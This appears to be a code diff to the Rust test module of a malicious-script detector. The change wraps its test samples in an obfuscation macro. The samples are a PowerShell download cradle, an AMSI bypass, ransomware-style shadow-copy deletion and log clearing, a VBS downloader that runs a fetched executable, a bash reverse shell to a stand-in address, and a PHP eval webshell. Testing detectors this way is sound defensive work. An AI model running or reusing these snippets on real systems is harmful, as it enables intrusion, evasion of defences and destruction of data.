@@ -495,6 +495,7 @@ fn web(h: Hits, len: usize, out: &mut Vec<Finding>) {
 #[cfg(test)]
 mod tests {
     use super::*;
+    use crate::heuristics::util::obf_str;
 
     fn run(lang: ScriptLang, text: &str) -> (i32, Vec<&'static str>) {
         let mut out = Vec::new();
@@ -506,7 +507,7 @@ mod tests {
     fn powershell_cradle_and_encoded() {
         let (score, ids) = run(
             ScriptLang::PowerShell,
-            "powershell -NoP -W Hidden -EncodedCommand SQBFAFgA\nIEX (New-Object Net.WebClient).DownloadString('http://x.test/a')",
+            &obf_str!("powershell -NoP -W Hidden -EncodedCommand SQBFAFgA\nIEX (New-Object Net.WebClient).DownloadString('http://x.test/a')"),
         );
         assert!(ids.contains(&"ps.download_exec") && ids.contains(&"ps.encoded_command"), "{ids:?}");
         assert!(score >= 90, "{score}");
@@ -525,15 +526,19 @@ mod tests {
     fn amsi_bypass() {
         let (_, ids) = run(
             ScriptLang::PowerShell,
-            "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)",
+            &obf_str!(
+                "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)"
+            ),
         );
         assert!(ids.contains(&"ps.amsi_bypass"));
     }
 
     #[test]
     fn batch_ransomware_prep() {
-        let (score, ids) =
-            run(ScriptLang::Batch, "@echo off\nvssadmin delete shadows /all /quiet\nbcdedit /set {default} recoveryenabled No\nwevtutil cl System\n");
+        let (score, ids) = run(
+            ScriptLang::Batch,
+            &obf_str!("@echo off\nvssadmin delete shadows /all /quiet\nbcdedit /set {default} recoveryenabled No\nwevtutil cl System\n"),
+        );
         assert!(ids.contains(&"bat.shadow_delete") && ids.contains(&"bat.recovery_off"));
         assert!(score >= 80);
         let (clean, _) = run(ScriptLang::Batch, "@echo off\necho Hallo\ncopy a.txt b.txt\n");
@@ -544,7 +549,9 @@ mod tests {
     fn vbs_downloader() {
         let (score, ids) = run(
             ScriptLang::VbScript,
-            "Set x = CreateObject(\"MSXML2.XMLHTTP\")\nx.Open \"GET\", \"http://a.test/p\"\nSet s = CreateObject(\"ADODB.Stream\")\ns.SaveToFile \"p.exe\"\nSet w = CreateObject(\"WScript.Shell\")\nw.Run \"p.exe\"",
+            &obf_str!(
+                "Set x = CreateObject(\"MSXML2.XMLHTTP\")\nx.Open \"GET\", \"http://a.test/p\"\nSet s = CreateObject(\"ADODB.Stream\")\ns.SaveToFile \"p.exe\"\nSet w = CreateObject(\"WScript.Shell\")\nw.Run \"p.exe\""
+            ),
         );
         assert!(ids.contains(&"vbs.downloader") && ids.contains(&"vbs.download_exec"), "{ids:?}");
         assert!(score >= 55);
@@ -552,7 +559,7 @@ mod tests {
 
     #[test]
     fn shell_reverse_shell_and_clean() {
-        let (_, ids) = run(ScriptLang::Shell, "#!/bin/bash\nbash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n");
+        let (_, ids) = run(ScriptLang::Shell, &obf_str!("#!/bin/bash\nbash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n"));
         assert!(ids.contains(&"sh.reverse_shell"));
         let (score, _) = run(ScriptLang::Shell, "#!/bin/sh\nset -e\nmake && make install\n");
         assert_eq!(score, 0);
@@ -560,7 +567,7 @@ mod tests {
 
     #[test]
     fn php_webshell() {
-        let (_, ids) = run(ScriptLang::Php, "<?php eval($_POST['cmd']); ?>");
+        let (_, ids) = run(ScriptLang::Php, &obf_str!("<?php eval($_POST['cmd']); ?>"));
         assert!(ids.contains(&"php.eval_input"));
     }
 }
